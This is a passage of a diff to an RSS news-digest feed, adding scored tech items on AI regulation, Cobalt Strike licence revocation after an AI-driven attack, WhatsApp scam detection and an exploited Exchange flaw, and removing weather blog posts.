+    <p><a href="https://www.ibm.com/think/topics/cryptography">Cryptography</a> involves using math and algorithms to secure information on the web, underpinning technologies like encrypted messaging and cryptocurrency. Last week, major players in tech, including Google, Microsoft, Amazon, Apple, OpenAI, and Anthropic, <a href="https://www.theverge.com/ai-artificial-intelligence/1049263/cisa-anthropic-openai-cryptographic-security-statement">announced their support</a> for the <a href="https://www.theverge.com/tech/1048962/the-nsa-wants-to-speed-up-the-move-to-post-quantum-cryptography">US government’s push</a> to move to post-quantum cryptography standards. <a href="https://www.theverge.com/ai-artificial-intelligence/1050928/openai-anthropic-weaknesses-internet-cryptography">OpenAI and Anthropic later shared</a> that their unreleased AI models each found flaws in current cryptographic systems, but added that they don’t pose an “immediate threat to the public.”</p>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">Anthropic says its new safeguards aren’t meant to prevent users from adding encryption to an app, developing non-cryptographic quantum algorithms, or finding bugs in cryptography code. It also notes that the policy may block some “non-violative” work, like the design of new cryptography or certain math research, but the company plans to continue refining its safeguards in response to feedback.</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>Microsoft says ‘humanity has lost control’ of AI, and it’s time to do something about it</title>
+<link>https://www.theverge.com/policy/1052098/microsoft-president-brad-smith-ai-safety</link>
+<guid isPermaLink="false">30fa94ce66572911</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Verge</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Brad Smith says humanity has lost control of AI and calls for legislation, big news from Microsoft leadership. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Verge&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Microsoft President Brad Smith delivered a stark warning to a crowd gathered in Washington, DC, on Tuesday: &amp;quot;Humanity has lost control, collectively, over the AI we have created.&amp;quot; The response, he said, should be swift legislative action as Congress&amp;#x27; balance of power shifts. Smith said that IT teams across universities, utilities, and every other sector […]&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> Brad Smith says humanity has lost control of AI and calls for legislation, big news from Microsoft leadership. (score 8)<p>From <b>The Verge</b>.</p><hr/>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">Microsoft President Brad Smith delivered a stark warning to a crowd gathered in Washington, DC, on Tuesday: “Humanity has lost control, collectively, over the AI we have created.” The response, he said, should be swift legislative action as Congress’ balance of power shifts.</p>
+    <h1>Microsoft says ‘humanity has lost control’ of AI, and it’s time to do something about it</h1>
+    <p class="duet--article--dangerously-set-cms-markup cbn62fh cbn62fg _19wv7tca _19wv7tc1">The company’s president is hopeful the new Congress will act.</p>
+    <img src="https://platform.theverge.com/wp-content/uploads/sites/2/2026/12/gettyimages-2308307333.jpg?quality=90&amp;strip=all&amp;crop=0.0032851511169483%2C0%2C99.993429697766%2C100&amp;w=2400" alt="US-TECHNOLOGY-AI-MICROSOFT"/>
+    <img src="https://platform.theverge.com/wp-content/uploads/sites/2/2026/12/gettyimages-2308307333.jpg?quality=90&amp;strip=all&amp;crop=0.0032851511169483%2C0%2C99.993429697766%2C100&amp;w=2400" alt="US-TECHNOLOGY-AI-MICROSOFT"/>
+    <img src="https://platform.theverge.com/wp-content/uploads/sites/2/2025/01/Lauren_BLURPLE.jpg?quality=90&amp;strip=all&amp;crop=0%2C0%2C100%2C100&amp;w=96" alt="Lauren Feiner"/>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">Smith said that IT teams across universities, utilities, and every other sector are exhausted. Hacks once thought only possible by a nation-state are being carried out by savvy individuals, and the rate of cyberattacks has essentially doubled in the last half of the year. The encryption upon which all of our bank accounts and water supplies are protected is under threat of being broken, he told the crowd at an event convened by Microsoft at the Gallup Building.</p>
+    <p>To address AI risks, the US must take much bolder and legally binding action, Smith proposed. He praised the Trump administration’s actions, including launching the <a href="https://www.theverge.com/ai-artificial-intelligence/1004609/trump-names-his-super-intelligence-force-headed-by-spy-chief-jay-clayton">Super Intelligence Task Force</a> and imposing <a href="https://www.theverge.com/ai-artificial-intelligence/951703/anthropic-shutdown-export-controls">export controls on powerful AI models</a>, but added, “We don’t think that we’re going fast enough or far enough as a country or as a planet.”</p>
+    <p class="duet--article--dangerously-set-cms-markup c39lj12 _19wv7tc9">To address AI risks, the US must take much bolder and legally binding action, Smith proposed</p>
+    <p>Alongside Smith’s appearance, Microsoft proposed a five-step plan for stronger, legally binding AI guardrails. Those steps, Smith wrote in a <a href="https://blogs.microsoft.com/blog/2026/12/08/ai-safety-cant-wait/">blog post</a>, are:</p>
+    <ol>
+      <li>Place legal limits on the development and use of the most dangerous AI capabilities.</li>
+      <li>Adopt safety regulation, including government evaluations, for advanced frontier models.</li>
+      <li>Mobilize the broader tech ecosystem to prevent AI misuse, including by requiring that cloud service providers know the customers who are accessing AI models.</li>
+      <li>Build societal resilience and effective response capabilities for AI incidents.</li>
+      <li>Strengthen international collaboration.</li>
+    </ol>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">The proposal largely stops short of supporting specific bills, but it lays out underlying principles for legislation. Microsoft’s most tangible suggestions include requiring cloud services providers to adhere to know your customer (KYC) standards for access to certain high-risk model capabilities, and empowering a government authority to require additional assessments on AI deployments and halt certain activities while evaluating risks.</p>
+    <p>The steps are generally in line with <a href="https://www.theverge.com/policy/995534/a-brief-history-of-ai-executives-calling-for-regulation">calls from others in the industry</a> who <a href="https://www.theverge.com/ai-artificial-intelligence/1046511/anthropic-ceo-dario-amodei-ai-slowdown">have warned</a> that they need an external force to slow down AI development as the largest players are locked in a heated competition.</p>
+    <p>This is far from the first time that Microsoft and its AI industry peers have advocated for new regulation, which critics argue is often meant to <a href="https://www.theverge.com/ai-artificial-intelligence/995186/is-big-techs-ai-slowdown-a-safety-pact-or-a-cartel">entrench their own market power</a>. Smith waved off the idea that Microsoft has a self-interested angle beyond a belief in “building economic value that lasts.” He said Microsoft has never believed in “getting rich quick,” and rather has steadily remained one of the most valuable companies since 1993.</p>
+    <p class="duet--article--dangerously-set-cms-markup c39lj12 _19wv7tc9">Smith waved off the idea that Microsoft has a self-interested angle beyond a belief in “building economic value that lasts”</p>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">Smith also criticized tech companies’ tendency to oppose regulation by warning that it could slow US progress against China in the AI race. “This race has no clear finish line and it’s being run without any rules at all. If this is truly one of the most important races in the history of humanity, shouldn’t we have some rules for it?” he said.</p>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">With Democrats taking over both chambers of Congress in January and a bipartisan appetite for AI guardrails, Smith sees an opening for significant policy action. “If there’s one thing I’ve found over the years, new members typically have higher ambition, especially when they first begin,” Smith told reporters after the event. “And people have a way of living up to the expectations set for them.”</p>
+    <p class="duet--article--dangerously-set-cms-markup c39lj12 _19wv7tc9">“If this is truly one of the most important races in the history of humanity, shouldn’t we have some rules for it?”</p>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">Smith’s greatest concern is a “paralyzing” fatalism “for not just the tech sector, but for everyone who works on Capitol Hill.” When he visited lawmakers after the November election, he said, he heard that his boldest proposals would be impossible until disaster strikes. Smith invoked policy responses to past catastrophes — like the September 11th terrorist attacks and medicine developed in the 1930s that accidentally poisoned children — to describe the bold course corrections AI needs. After 9/11, he said, Congress realized they could cut off terrorists from financing via KYC rules, and after the tragedy around the children’s medicines, Congress gave the Food and Drug Administration more oversight over the sector.</p>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">With a new Congress being sworn in on January 3rd, it should not wait for such tragedy to strike to take action, Smith said. “We cannot remain paralyzed by the difficulty of what lies ahead.”</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>Netflix&#x27;s &quot;Taste&quot; Test • Microsoft&#x27;s Final Frontier (of AI)</title>
+<link>https://spyglass.org/thoughts-on-netflixs-taste-test-microsofts-final-frontier-of-ai/</link>
+<guid isPermaLink="false">0c0f8164b83692de</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>Spyglass</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Kafka on Microsoft trying to pace the AI frontier, a take on your own company&amp;#x27;s strategy. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Spyglass&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Netflix seems back in full-on testing mode with a focus on the 3 Ts: taste, talent, and theaters. Meanwhile, Microsoft is out there trying to shift some goal posts around AI as they too wish to &amp;quot;pace&amp;quot; (or even pause) the frontier. Read on for thoughts on.&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> Kafka on Microsoft trying to pace the AI frontier, a take on your own company&#x27;s strategy. (score 7)<p>From <b>Spyglass</b>.</p><hr/>
+    <h1>Netflix's "Taste" Test • Microsoft's Final Frontier (of AI)</h1>
+    <p>Netflix seems back in full-on testing mode with a focus on the 3 Ts: taste, talent, and theaters. Meanwhile, Microsoft is out there trying to shift some goal posts around AI as they too wish to "pace" (or even pause) the frontier. Read on for thoughts on...</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>The man who found ‘Bliss’ has died ↦</title>
+<link>https://sixcolors.com/link/2026/12/the-man-who-found-bliss-has-died/</link>
+<guid isPermaLink="false">0b1d5155e182ef67</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>Six Colors</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; The photographer behind Windows XP&amp;#x27;s famous Bliss photo has died, a fun bit of computing history. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Six Colors&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Aidin Vaziri of the SF Chronicle: The Bay Area photographer behind what is widely considered the most viewed picture of all time has died. Charles “Chuck” O’Rear, the former St. …&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> The photographer behind Windows XP&#x27;s famous Bliss photo has died, a fun bit of computing history. (score 7)<p>From <b>Six Colors</b>.</p><hr/><h3>by Jason Snell</h3><h1><a href="https://www.sfchronicle.com/bayarea/article/charles-chuck-orear-windows-22566791.php">The man who found ‘Bliss’ has died</a></h1>
+
+					<p><a href="https://www.sfchronicle.com/bayarea/article/charles-chuck-orear-windows-22566791.php">Aidin Vaziri of the SF Chronicle</a>:</p><blockquote><p>
+  The Bay Area photographer behind what is widely considered the <a href="https://thephotosociety.org/wp-content/uploads/bliss4.jpg">most viewed picture of all time</a> has died.</p>
+<p>  <a href="https://thephotosociety.org/member/charles-orear/">Charles “Chuck” O’Rear,</a> the former St. Helena photojournalist whose photograph of a rolling green Sonoma County hillside became the default wallpaper for <a href="https://x.com/Windows/status/455730452104744960">Microsoft Windows XP</a>, died Nov. 17 in Hendersonville, N.C., after a short battle with cancer, according to his wife, Daphne Larkin. He was 84.</p>
+<p>  The photograph, known as “Bliss,” was taken almost by accident in January 1996. O’Rear was driving along Highway 121 near the Napa-Sonoma county line when he stopped to photograph a hillside covered in bright green grass after winter rains, he told <a href="https://people.com/human-interest/how-an-unlikely-love-story-inspired-bliss-famous-microsoft-photo/">People</a> in 2021.</p>
+<p>  “Photographers like to become famous for pictures they created,” O’Rear told the <a href="https://napavalleyregister.com/star/lifestyles/st-helena-charles-chuck-orear-obituary-photography-bliss/article_45be47fb-edbe-4301-8fa0-75cdbfb77a4b.html">St. Helena Star</a> in 2010. “I didn’t ‘create’ this. I just happened to be there at the right moment and documented it.”￼
+</p></blockquote><p><a href="https://maps.app.goo.gl/jkMs4wfUmmjw3Lan7?g_st=ic">The Windows XP hill</a> is half an hour from my house. I should probably visit and pay my respects.</p>]]></content:encoded>
+</item>
+<item>
+<title>Fortra Revokes All Current Cobalt Strike License Keys After Reported AI-Driven Cyberattack</title>
+<link>https://thehackernews.com/2026/12/fortra-revokes-all-current-cobalt.html</link>
+<guid isPermaLink="false">9f2ac45d146cd2db</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Hacker News</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Fortra revoked every Cobalt Strike license key after an AI-driven attack, a striking key revocation response. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Hacker News&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Fortra has taken the step of revoking all current Cobalt Strike license keys following what it described as an artificial intelligence (AI)-driven &amp;quot;cybersecurity event.&amp;quot; Although an investigation into the incident is ongoing, the company said it believes customer information or Cobalt Strike download packages were not impacted. Last week, Fortra said it took immediate precautionary measures,&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> Fortra revoked every Cobalt Strike license key after an AI-driven attack, a striking key revocation response. (score 7)<p>From <b>The Hacker News</b>.</p><hr/>
+    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgMOr6jehw1pK_XX7qwVZsd0Vi2hEW5xCV26h0doz9OjyqmidNptrsqDGcIqsRJW2HK975kPdcg3YZFCwAzmZdkvDiOmBxKOeNZwoEBv5qcsrt31SYFeDjTfE803WHuTXUaVrOzDfvS6ChfjMBkTMe6UPL4Kp-Sv3r5_zMkyM42sy7VlXOGjjCLrVRryCcl/s1600/cobalt-popped.jpg"/>
+    <p>Fortra has taken the step of revoking all current Cobalt Strike license keys following what it described as an artificial intelligence (AI)-driven "cybersecurity event."</p>
+    <p>Although an <a href="https://status.fortra.com/incidents/563daeea-043f-4ecb-9a16-f1dd19c77974">investigation into the incident</a> is ongoing, the company said it believes customer information or Cobalt Strike download packages were not impacted.</p>
+    <p>Last week, Fortra said it took immediate precautionary measures, including taking the <a href="https://download.cobaltstrike.com/download">Cobalt Strike download server</a> offline, along with temporarily disabling externally-facing services associated with -</p>
+    <ul>
+      <li>Cobalt Strike</li>
+      <li>Brand Protection</li>
+      <li>Suspicious Email Analysis (SEA)</li>
+      <li>Cloud Email Protection (CEP)</li>
+    </ul>
+    <p>In an update <a href="https://www.cobaltstrike.com/blog/cobalt-strike-4131-and-license-reissuance">published</a> Monday, Fortra said it has revoked all current license keys and is taking the following steps -</p>
+    <ul>
+      <li>Releasing a 4.13.1 version that's functionally the same as 4.13 but rejects any 4.13 license and accepts new 4.13.1 licenses.</li>
+      <li>Reissuing new license files to all customers.</li>
+    </ul>
+    <p>"The Fortra Customer Operations team has already started the process, and our goal is that all customers have received their new 4.13.1 license keys by the end of this week," the company said.</p>
+    <p>Besides urging users to migrate towards 4.13.1 as early as possible, Fortra said it's working to restore access to the Cobalt Strike download service.</p>
+    <p>The development comes amid a <a href="https://thehackernews.com/2026/10/chinese-hackers-use-ai-powered-artex-to.html">surge</a> in <a href="https://thehackernews.com/2026/12/ai-assisted-hacker-breaches-apereo-cas.html">AI-fueled attacks</a>, even as government agencies have <a href="https://www.nsa.gov/Press-Room/Press-Releases-Statements/Press-Release-View/Article/4662430/nsa-advises-immediate-transition-to-post-quantum-cryptography-to-protect-nation/">urged</a> organizations to accelerate their transition to post-quantum cryptography in the wake of cryptographic breakthroughs discovered using the technology. </p>
+    <p>According to <a href="https://viz.greynoise.io/articles/7a036a66-1af0-48b3-a05a-2ede309b5006">data</a> from GreyNoise, an estimated 2,238 attacks have been recorded against its honeypot networks from AI offensive frameworks such as ARTEX (and its forks) or CyberStrikeAI from 207 IP addresses over the last 90 days.</p>
+    <p>These attacks have singled out various enterprise products, such as SonicWall SonicOS, Cisco Firepower Management Center, Juniper SRX, Check Point, Cisco IOS, and Palo Alto Networks PAN-OS devices.</p>
+    <p><a href="https://news.google.com/publications/CAAqLQgKIidDQklTRndnTWFoTUtFWFJvWldoaFkydGxjbTVsZDNNdVkyOXRLQUFQAQ">Google News</a>,</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>WhatsApp Rolls Out On-Device Scam Detection With End-to-End Encryption Preserved</title>
+<link>https://thehackernews.com/2026/12/whatsapp-rolls-out-on-device-scam.html</link>
+<guid isPermaLink="false">04a080dbaaa2c32a</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Hacker News</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; WhatsApp adds on-device scam detection without breaking end-to-end encryption. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Hacker News&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Meta-owned WhatsApp has begun to roll out Scam Alert, an optional feature that warns users when they receive a message from someone that&amp;#x27;s likely a scam. Scam Alert &amp;quot;warns you when a message from someone you don&amp;#x27;t know might be a scam,&amp;quot; WhatsApp said in a blog post. &amp;quot;Scam Alert will pause the chat and give you more information, like where they&amp;#x27;re messaging you from, and any groups you have in&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> WhatsApp adds on-device scam detection without breaking end-to-end encryption. (score 7)<p>From <b>The Hacker News</b>.</p><hr/>
+    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgaYvApiNWZUFStiFnXfcnsLF_HMnfdj37RWGpN2GebqGyQS7zdMYAXCvs1Zgf3nP6Qz1i3JsW_1cCdormMFtLGC9r_oECQgC8KEi_dBeqHIuyuK6WL6AoYAUuxYvRpMKtHJxO67o-cFVooCgMK7Aowzhp0MBuNW9xIN0ghH3jsVT6mvWh5IZv_bM0KjpVm/s1600/whatsapp-scam.png"/>
+    <p>Meta-owned WhatsApp has begun to roll out Scam Alert, an optional feature that warns users when they receive a message from someone that's likely a scam.</p>
+    <p>Scam Alert "warns you when a message from someone you don't know might be a scam," WhatsApp <a href="https://blog.whatsapp.com/scam-alert-your-new-scam-spotting-sidekick">said</a> in a blog post. "Scam Alert will pause the chat and give you more information, like where they're messaging you from, and any groups you have in common with the sender."</p>
+    <p>Upon receiving the alert, users are in complete control of what happens next: either they can block and report the chat, or mark it as a chat to continue the conversation.</p>
+    <p>The popular messaging platform also emphasized that Scam Alert runs entirely on users' devices and personal messages remain private and are protected with end-to-end encryption.</p>
+    <p>The feature was <a href="https://thehackernews.com/2026/08/threatsday-ghostjacking-ai-attacks.html#on-device-scam-detection">first teased</a> earlier this August, with Meta detailing the use of a device-based machine learning model to alert users of potential scam messages. The model is trained on patterns observed in scam conversations from reports that users have sent to the company.</p>
+    <p>"It performs probabilistic classification based on conversational structure and linguistic signals. No content is automatically reported to WhatsApp, Meta, or any third party," Meta's engineering team said. "If the model identifies a message as a likely scam attempt, the user sees a warning in the chat, which is not visible to the other person."</p>
+    <p>Users can enable the feature by navigating to Settings &gt; Account &gt; Scam Alert. The feature is being first offered in countries where English is widely spoken, before expanding to other languages next year.</p>
+    <p>"Every once in a while, Scam Alert may raise a warning on a chat that turns out to be fine," WhatsApp said. "If that happens, you can mark the chat as trusted, and if you want, send it to WhatsApp to help make Scam Alert better for everyone."</p>
+    <p>The development comes a week after WhatsApp <a href="https://thehackernews.com/2026/12/whatsapp-to-force-iphone-users-to.html">urged</a> Apple iOS users to update their devices to the latest version to counter threats posed by iOS exploit kits like Coruna and DarkSword that are being used to infect vulnerable iPhones running older versions of the mobile operating system with malware.</p>
+    <p>In a separate post, WhatsApp said the effort is part of its ongoing collaboration with the Securities and Exchange Board of India (SEBI) to fight frauds and scams.</p>
+    <p>"Through ongoing engagement and sharing insights into real-world investment fraud scenarios, from unsolicited stock tips to promises of unusually high returns, SEBI has contributed valuable expertise to the development of investment scam detection capabilities within WhatsApp’s broader efforts to build features that help protect people from scams," Meta <a href="https://about.fb.com/news/2026/12/whatsapp-launches-scam-alert-strengthens-collaboration-with-sebi-to-drive-awareness-on-investment-scams-in-india/">said</a>.</p>
+    <p><a href="https://news.google.com/publications/CAAqLQgKIidDQklTRndnTWFoTUtFWFJvWldoaFkydGxjbTVsZDNNdVkyOXRLQUFQAQ">Google News</a>,</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>CISA Warns of Critical Microsoft Exchange Flaw Hackers Are Exploiting to Target Email Accounts</title>
+<link>https://thehackernews.com/2026/12/cisa-warns-of-critical-microsoft.html</link>
+<guid isPermaLink="false">729fce70c323579d</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Hacker News</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; CISA flags an actively exploited critical Exchange flaw, Microsoft security news you&amp;#x27;ll hear about at work. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Hacker News&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;The U.S. Cybersecurity and Infrastructure Security Agency (CISA) on Monday added a critical security flaw impacting Microsoft Exchange to its Known Exploited Vulnerabilities (KEV) catalog, citing evidence of active exploitation. The vulnerability, tracked as CVE-2026-145693 (CVSS score: 9.3), has been described as a spoofing vulnerability impacting Exchange Server. &amp;quot;Microsoft Exchange Server&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> CISA flags an actively exploited critical Exchange flaw, Microsoft security news you&#x27;ll hear about at work. (score 7)<p>From <b>The Hacker News</b>.</p><hr/>
+    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjczKcOw_f18-h0YDeAKCTW4W4qU7zNAIQ0Fm4dX3P6bzMqGRecHaHdkksO3ddGK2HQNh6RojZqYYOGR4WqUKtzN4xPKhGwZaSbBMs0qZQaUj96ksGa6_SVsV9vDpYq73F6ry7DA-sHSKQTYwVoqNyeQsOXVJJECfc6WOxPESuuSmPWN9OAiJx37JvkuoUT/s1600/cisa-ex.jpg"/>
+    <p>The U.S. Cybersecurity and Infrastructure Security Agency (CISA) on Monday <a href="https://www.cisa.gov/news-events/alerts/2026/12/07/cisa-adds-one-known-exploited-vulnerability-catalog">added</a> a critical security flaw impacting Microsoft Exchange to its Known Exploited Vulnerabilities (<a href="https://www.cisa.gov/known-exploited-vulnerabilities-catalog">KEV</a>) catalog, citing evidence of active exploitation.</p>
+    <p>The vulnerability, tracked as <a href="https://thehackernews.com/2026/12/new-microsoft-exchange-zero-day-cve.html">CVE-2026-145693</a> (CVSS score: 9.3), has been described as a spoofing vulnerability impacting Exchange Server.</p>
+    <p>"Microsoft Exchange Server contains an improper neutralization of input during web page generation vulnerability in Outlook on the web," CISA said.</p>
+    <p>"An unauthenticated attacker can send a specially crafted email that, when viewed by a user in OWA [Outlook Web Access], can execute attacker-controlled script in the user's session, allowing the attacker to read or send mail as that user."</p>
+    <p>Microsoft has confirmed that exploitation of the vulnerability has been detected in the wild, adding that the mitigation is identical to the one previously released for <a href="https://thehackernews.com/2026/05/on-prem-microsoft-exchange-server-cve.html">CVE-2026-42897</a>, a cross-site scripting (XSS) vulnerability exploited in zero-day attacks and patched in June.</p>
+    <p>It also emphasized that the "emergency mitigation" is not a permanent security update. "It does not protect OWA sessions accessed through Internet Explorer or Microsoft Edge in Internet Explorer mode because those browsers do not support the Content Security Policy (CSP) protection used by the mitigation," it added.</p>
+    <p>According to data from the Shadowserver Foundation, there are <a href="https://dashboard.shadowserver.org/statistics/combined/time-series/?date_range=30&amp;source=exchange&amp;source=exchange6&amp;tag=cve-2026-42897%2B&amp;dataset=unique_ips&amp;limit=100&amp;group_by=geo&amp;stacking=stacked&amp;auto_update=on">more than 5,400 internet-exposed Exchange Server instances</a> that are still vulnerable to CVE-2026-42897. Most of the instances are <a href="https://dashboard.shadowserver.org/statistics/combined/tree/?date_range=1&amp;source=exchange&amp;source=exchange6&amp;tag=cve-2026-42897%2B&amp;data_set=count&amp;scale=log&amp;auto_update=on">located</a> in the U.S., Germany, Russia, the U.K., France, China, Italy, Austria, Australia, and Canada. In all, there are <a href="https://dashboard.shadowserver.org/statistics/combined/time-series/?date_range=30&amp;source=exchange&amp;source=exchange6&amp;dataset=unique_ips&amp;limit=100&amp;group_by=geo&amp;stacking=stacked&amp;auto_update=on">about 78,500 instances</a> that are publicly accessible.</p>
+    <p>The Windows maker has credited Proofpoint researcher Gregory Lesnewich with discovering and reporting the flaw. However, no additional details of the exploitation activity have been made public.</p>
+    <p>When reached for comment, a Proofpoint spokesperson told The Hacker News that they are still working with Microsoft to confirm details and additional information, stating the company does not have anything further to share at this stage beyond what's included in the CVE disclosure.</p>
+    <p>In light of active exploitation, Federal Civilian Executive Branch (FCEB) agencies have been recommended to apply the necessary mitigations by December 10, 2026.</p>
+    <p><a href="https://news.google.com/publications/CAAqLQgKIidDQklTRndnTWFoTUtFWFJvWldoaFkydGxjbTVsZDNNdVkyOXRLQUFQAQ">Google News</a>,</p>
+  ]]></content:encoded>
+</item>
 <item>
 <title>Filler Up! Heavy Rain and Snow is Now a Certainty for the Pacific Northwest</title>
 <link>https://cliffmass.blogspot.com/2026/12/filler-up-heavy-rain-and-snow-is-now.html</link>
@@ -3028,356 +3408,5 @@ teaching. His was a distinctly American story.</p>
 <p>An <code>NSStatusItem</code> in the menu bar does <em>not</em> count as the app being visible. What does Apple have against <a href="https://mjtsai.com/blog/2026/11/17/full-disk-access-in-macos-27-3/#full-disk-access-in-macos-27-3-update-2026-11-20">relaunching apps</a>?</p>
 
 <p>Speaking of <code>LSUIElement</code>, I&rsquo;m also seeing a bug in Golden Gate where clicking on an <code>NSStatusItem</code> doesn&rsquo;t pull down its menu if another app is in full screen mode. (Previous versions of macOS also had this bug, but only when the Mac had multiple displays.) The workaround is to hide the Dock icon of the <code>NSStatusItem</code> app.</p>]]></content:encoded>
-</item>
-<item>
-<title>Major Pacific Cyclone Will Make Landfall on the Northwest Coast Bringing Strong Winds: The El Nino &quot;Vacation&quot; Continues</title>
-<link>https://cliffmass.blogspot.com/2026/11/major-pacific-cyclone-will-make.html</link>
-<guid isPermaLink="false">1fdc08073f66c0a8</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Cliff Mass Weather Blog</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; On your always-include list. (score 10)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Cliff Mass Weather Blog&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;A strong midlatitude cyclone (low-pressure center) is off our coast and will make landfall tomorrow, bringing heavy precipitation, low pressure, strong winds, and power outages. The latest satellite imagery is stunning. Consider this afternoon&amp;#x27;s water vapor imagery (below). You can see the center of the circulation directly off the northern CA coast. The high-resolution image is equally impressive, with cold, unstable air circling the southern side of the low (unstable air with cumulus and cumul&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> On your always-include list. (score 10)<p>From <b>Cliff Mass Weather Blog</b>.</p><hr/><p><span style="font-size: medium;"><b>A strong midlatitude cyclone (low-pressure center) is off our coast and will make landfall tomorrow, bringing heavy precipitation, low pressure, strong winds, and power outages.</b></span></p><p><span style="font-size: medium;">The latest satellite imagery is stunning.</span></p><p><span style="font-size: medium;">Consider this afternoon's water vapor imagery (below).&nbsp; You can see the center of the circulation directly off the northern CA coast.</span></p><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgVuvrv_86tHu_fySRMEdA0AGV27MZ_dZApH4GRvYKqPFoT1o6m6w3O4_Iy3djGw9p90qVf9qJIcu1WafN_YISRQUcZN3c7sF1Iwrn9j4eoc-cMRtT_9fckzk5AzyxeVLjOnajI36eysBYE1XlotMJOGJypI0QvIeX8Djxtb1yfPab4CZB0j5LhVsLSEt4/s1006/Screenshot%202026-11-29%20at%204.51.16%E2%80%AFPM.png" style="margin-left: 1em; margin-right: 1em;"><span style="font-size: medium;"><img border="0" height="279" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgVuvrv_86tHu_fySRMEdA0AGV27MZ_dZApH4GRvYKqPFoT1o6m6w3O4_Iy3djGw9p90qVf9qJIcu1WafN_YISRQUcZN3c7sF1Iwrn9j4eoc-cMRtT_9fckzk5AzyxeVLjOnajI36eysBYE1XlotMJOGJypI0QvIeX8Djxtb1yfPab4CZB0j5LhVsLSEt4/s320/Screenshot%202026-11-29%20at%204.51.16%E2%80%AFPM.png" width="320" /></span></a></div><span style="font-size: medium;"><br /></span><div class="separator" style="clear: both; text-align: left;"><span style="font-size: medium;">The high-resolution image is equally impressive, with cold, unstable air circling the southern side of the low (unstable air with cumulus and cumulonimbus clouds).</span></div><div class="separator" style="clear: both; text-align: left;"><span style="font-size: medium;">&nbsp;</span></div><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjgS-Z2uZbXfnx1G59n1dkcoKIhtXbUeWW3d_-4fijkqcPiAD0PINhpW6MV65SnhsVCcVy4u0jqQpeEVJCWaQz7G8MfbGS-18-qL_OTs93O8SFJ1XTyOTw4e5Iwbfo0j4t10mCbhMsPTutkijHmtY-AtLnVZCSgRYjc2pzzSSHOOqq2oq_duWQozn2tZg4/s1100/Screenshot%202026-11-29%20at%204.55.22%E2%80%AFPM.png" style="margin-left: 1em; margin-right: 1em;"><span style="font-size: medium;"><img border="0" height="308" 